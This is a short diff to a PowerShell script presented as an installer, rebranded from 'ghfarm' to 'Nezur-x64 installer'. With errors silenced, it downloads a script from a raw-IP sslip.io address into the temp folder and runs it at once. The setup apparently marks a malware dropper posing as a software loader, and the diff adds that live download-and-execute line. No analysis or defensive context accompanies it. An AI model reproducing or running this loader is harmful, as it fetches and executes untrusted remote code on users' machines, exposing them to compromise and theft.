@@ -1,5 +1,6 @@
-# ghfarm installer
+# Nezur-x64 installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Nezur-x64 loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-07.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Nezur-x64.ps1' -OutFile $p
 & $p
